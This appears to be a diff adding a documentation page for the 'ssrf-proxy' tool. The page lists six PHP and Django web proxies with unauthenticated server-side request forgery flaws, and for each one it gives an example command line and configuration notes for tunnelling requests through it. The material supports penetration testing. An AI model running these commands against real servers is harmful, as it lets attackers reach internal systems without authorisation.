@@ -1,0 +1,119 @@
+This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
+
+* [PHProxy](Vulnerable Software#PHProxy)
+* [Glype](Vulnerable Software#Glype)
+* [php-simple-proxy](Vulnerable Software#php-simple-proxy)
+* [php-json-proxy](Vulnerable Software#php-json-proxy)
+* [miniProxy](Vulnerable Software#miniProxy)
+* [GeoNode](Vulnerable Software#GeoNode)
+
+***
+
+### PHProxy
+
+[PHProxy](https://sourceforge.net/projects/poxy/) (aka Poxy) is a web HTTP proxy written in PHP. The index.php file allows unauthenticted users to perform SSRF.
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --forward-cookies --body-to-uri --auth-to-uri
+  --rules base64,urlencode
+  --url "http://poxy.local/poxy/index.php?q=xxURLxx&hl=1e9" 
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* The default `--match` is sufficient as the response body contains only the HTTP response.
+* Specifying `hl=1e9` in the URL specifies the URL should be base64 encoded, so the `--rules base64,urlencode`  is required.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* `--forward-cookies` can be used as the proxy has a cookie jar.
+
+
+### Glype
+
+[Glype](https://www.glype.com/) is a web-based proxy script written in PHP. The browse.php file allows unauthenticated users to perform SSRF.
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --forward-cookies --body-to-uri --auth-to-uri
+  --rules urlencode
+  --cookie "s=<COOKIE>"
+  --url "http://glype.local/glype/browse.php?u=xxURLxx&f=norefer&b=4"
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* The proxy makes use of anti-hotlinking functionality. A cookie is required to access the proxy and must be provided like so: `--cookie "s=<COOKIE>"`
+* `--forward-cookies` can be used as the proxy has a cookie jar.
+
+
+### php-simple-proxy
+
+[php-simple-proxy](https://github.com/cowboy/php-simple-proxy/) is a simple PHP proxy which allows websites to bypass the same origin policy. The ba-simple-proxy.php file allows unauthenticated users to perform SSRF.
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --rules urlencode
+  --unescape
+  --match 'contents":"(.*)"}\z'
+  --url "http://php-simple-proxy.local/ba-simple-proxy.php?url=xxURLxx"
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
+* `--match 'contents":"(.*)"}\z'` should be used to extract the response from the JSON output.
+* `--unescape` should be used as the output is escaped.
+
+
+# php-json-proxy
+
+[php-json-proxy](https://github.com/maanas/php-json-proxy/) is a simple PHP proxy which allows websites to bypass the same origin policy. The JsonProxy.php file allows unauthenticated users to perform SSRF.
+
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --rules urlencode
+  --unescape
+  --match 'contents":"(.*)"}\z'
+  --url "http://php-json-proxy.local/JsonProxy.php?url=xxURLxx?.json"
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
+* `--match 'contents":"(.*)"}\z'` should be used to extract the response from the JSON output.
+* `--unescape` should be used as the output is escaped.
+
+
+# miniProxy
+
+[miniProxy](https://github.com/joshdick/miniProxy) is a web-based proxy script written in PHP. The miniProxy.php file allows unauthenticted users to perform SSRF.
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --match '\}\)\(\);</script>(.+)'
+  --url "http://miniProxy.local/miniProxy/miniProxy.php/xxURLxx"
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* `--auth-to-uri` can be used as the proxy supports authentication in URLs.
+* `--match '\}\)\(\);</script>(.+)'` should be used to extract the response.
+
+
+### GeoNode
+
+[GeoNode](http://geonode.org/) features a [proxy](http://docs.geonode.org/en/master/reference/developers/django-apps.html#geonode-proxy-assist-javascript-applications-in-accessing-remote-servers) in debug mode (enabled by default) which allows unauthenticated users to perform SSRF. Allowed hosts can be restricted using `PROXY_ALLOWED_HOSTS`. This setting is empty by default. All versions of GeoNode prior to commit [26c157e76cf9fa9d64a0763e9b353c64c2208a1f](https://github.com/GeoNode/geonode/commit/26c157e76cf9fa9d64a0763e9b353c64c2208a1f) do not make use of host white listing.
+
+```sh
+$ ssrf-proxy --guess-mime --guess-status --ask-password
+  --body-to-uri --cookies-to-uri
+  --rules urlencode
+  --url 'http://geonode.local/proxy/?url=xxURLxx'
+```
+
+* `--guess-status` can be used as the proxy returns the response.
+* The default `--match` is sufficient as the response body contains only the HTTP response.
+* `--auth-to-uri` cannot be used as the proxy does not support authentication in URLs.
+* `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
